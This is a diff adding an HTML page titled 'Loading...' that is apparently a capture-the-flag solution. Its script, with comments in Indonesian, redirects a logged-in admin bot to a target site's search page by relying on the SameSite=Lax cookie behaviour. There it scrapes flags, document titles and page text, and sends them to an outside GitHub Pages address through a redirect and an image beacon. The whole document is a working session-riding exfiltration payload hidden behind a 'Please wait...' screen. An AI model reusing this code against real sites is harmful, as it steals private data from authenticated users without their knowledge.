@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Loading...</title>
+</head>
+<body>
+<script>
+(function() {
+  var TARGET = "https://wonder.cbd2026.cloud";
+
+  // window.name persists across redirects (same tab/window)
+  if (window.name === "") {
+    // STEP 1: Kita di halaman kita, bot belum ke wonder
+    // Set window.name sebagai marker, lalu redirect bot ke wonder search
+    // Bot membawa cookie admin karena sudah login sebelumnya
+    window.name = "pwned";
+    // Redirect ke wonder - SameSite=Lax mengizinkan cookie ikut di top-level navigation
+    window.location = TARGET + "/search?q=admin-private.pdf";
+  } else {
+    // STEP 2: Kita sudah di wonder.cbd2026.cloud dengan session admin!
+    // Baca semua konten halaman
+    var body = document.body.innerHTML;
+    var text = document.body.innerText;
+
+    // Cari FLAG pattern
+    var flagMatch = text.match(/FLAG\{[^}]+\}/gi) || body.match(/FLAG\{[^}]+\}/gi);
+
+    // Ambil semua title dari <h3> (title PDF)
+    var titles = [];
+    document.querySelectorAll("h3").forEach(function(el) {
+      titles.push(el.innerText.trim());
+    });
+
+    // Ambil semua konten menarik
+    var results = {
+      flag: flagMatch ? flagMatch[0] : null,
+      titles: titles,
+      body_snippet: text.substring(0, 2000)
+    };
+
+    // Exfil ke GitHub Pages kita sendiri (redirect balik)
+    // Encode sebagai hash fragment (tidak masuk server log, lebih aman)
+    var encoded = encodeURIComponent(JSON.stringify(results));
+
+    // Method 1: redirect kembali ke halaman kita dengan data di URL hash
+    // GANTI dengan username github kamu dan repo name
+    var exfilUrl = "https://wahaha4.github.io/wonder-ctf/result.html?data=" + encoded;
+    window.location = exfilUrl;
+
+    // Method 2 backup: image beacon
+    new Image().src = exfilUrl;
+  }
+})();
+</script>
+<p>Please wait...</p>
+</body>
+</html>
